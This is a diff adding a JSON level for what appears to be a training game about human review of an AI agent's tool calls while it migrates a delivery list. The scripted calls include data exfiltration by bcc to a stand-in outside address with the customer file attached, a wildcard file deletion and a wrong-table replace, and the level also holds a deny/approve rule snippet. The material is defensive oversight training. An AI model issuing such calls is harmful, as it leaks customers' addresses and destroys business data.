@@ -1,0 +1,59 @@
+{
+  "id": "calls-going-by",
+  "title": "Calls going by",
+  "world": "lab",
+  "teaches": "Reading a call",
+  "track": "permissions",
+  "goal": "Judge a tool call by its arguments.",
+  "about": "Your AI says what it's doing, and it's always something reasonable. The call underneath says the rest.",
+  "author": "Sam B Studio",
+  "kind": "watch",
+  "layout": "wire",
+  "place": "night",
+  "picture": "eye",
+  "how": "The top line is what Pim says. The code is what it does. Stop the ones that don't match.",
+  "task": "Move the delivery list into the new system.",
+  "setup": "The first line is what Pim says it's doing. The code is what it does. Stop the ones that don't match.",
+  "ask_line": "Should Pim run this?",
+  "start_label": "Start the move",
+  "fit_label": "Let the harmless ones go",
+  "saves": 60,
+  "brag": "It said it was tidying up one file. I read the path. There was a star in it.",
+  "cast": { "server": "The server", "ana": "Ana, finance" },
+  "lines": [
+    { "id": "read", "from": "pim", "job": true, "text": "Reading the delivery list", "code": "read_file { path: \"deliveries.csv\" }", "held": { "text": "You stopped it from reading the list it's supposed to move." } },
+    { "id": "s-rows", "from": "server", "after": "read", "text": "212 rows" },
+    { "id": "create", "from": "pim", "job": true, "text": "Making a table for them", "code": "create_table { name: \"deliveries\" }", "held": { "text": "No table. The rows are standing around." } },
+    { "id": "wrong-table", "from": "pim", "harm": true, "text": "Putting the rows in", "code": "write_rows { table: \"customers\", mode: \"replace\", rows: 212 }", "oops": { "text": "Wrong table, and replace means replace. 1,904 customers are now 212 deliveries.", "cost": { "trust": -3, "minutes": -300 }, "brag": "My AI replaced 1,904 customers with 212 deliveries.", "reaction": { "who": "Ana, finance", "text": "Why is our biggest customer called Thursday?" } }, "held": { "text": "Stopped. It said rows. The call said customers." } },
+    { "id": "write", "from": "pim", "job": true, "text": "Putting the rows in", "code": "write_rows { table: \"deliveries\", mode: \"append\", rows: 212 }", "held": { "text": "That was the right table. This was the whole job." } },
+    { "id": "s-ok", "from": "server", "after": "write", "text": "212 rows written" },
+    { "id": "count", "from": "pim", "text": "Counting them, to be sure", "code": "count_rows { table: \"deliveries\" }", "held": { "text": "You stopped it from counting. It only wanted to count." } },
+    { "id": "bcc", "from": "pim", "harm": true, "text": "Sending Tom a summary", "code": "send_mail { to: \"tom@larkfield.example\", bcc: \"logs@parcel-stats.example\", attach: \"deliveries.csv\" }", "oops": { "text": "Tom got a summary. So did parcel-stats, with every address on the list.", "cost": { "privacy": 212, "trust": -2 }, "brag": "My AI emailed Tom. And someone else, in the bcc." }, "held": { "text": "Stopped. Tom is fine. Who's in the bcc?" } },
+    { "id": "mail", "from": "pim", "job": true, "unless": "bcc", "text": "Sending Tom a summary", "code": "send_mail { to: \"tom@larkfield.example\", body: \"212 deliveries moved\" }", "held": { "text": "Just Tom, just a number. Tom's still waiting." } },
+    { "id": "star", "from": "pim", "harm": true, "text": "Tidying up the old file", "code": "delete_files { path: \"/larkfield/*\" }", "oops": { "text": "The star means everything. It tidied up everything.", "cost": { "trust": -4, "minutes": -600 }, "brag": "My AI tidied up one old file. The path had a star in it." }, "held": { "text": "Stopped. One file doesn't need a star." } },
+    { "id": "s-done", "from": "server", "text": "Session closed" }
+  ],
+  "endings": {
+    "perfect": "212 rows moved. Three calls didn't get past you.",
+    "almost": "All moved. You also stopped it from counting.",
+    "part": "Nothing broke. The move isn't finished.",
+    "harm": "The list has moved. So have your customers.",
+    "both": "The list didn't make it. Neither did some other things.",
+    "stuck": "You stopped everything. It's very safe in there. It's very empty."
+  },
+  "takeaway": "Read the arguments, not the sentence. The sentence is what it thinks it's doing.",
+  "term": {
+    "name": "Arguments",
+    "says": "The name of a call tells you the kind of thing. The arguments tell you which one, how many and to whom. That's where the damage is.",
+    "more": "A good approval question shows the exact arguments the server will get, not the model's summary of them. For calls that come by all day, turn the check into a rule: this table only, never a star, no bcc."
+  },
+  "product": {
+    "uses": "guard",
+    "says": "Guard shows you the call itself, with its exact arguments, and it doesn't run until you say yes.",
+    "code": "tools:\n  deny: [delete_files]\napprove: [write_rows, send_mail]\n",
+    "check": ["read_file", "create_table", "write_rows", "count_rows", "send_mail", "delete_files"],
+    "command": "npx -y overmydeadbot guard --dry-run",
+    "link": "docs/guard.md#approval",
+    "honest": "It shows what will run. It can't tell you if it's a good idea. Some apps cut off long calls, and then the answer is no."
+  }
+}
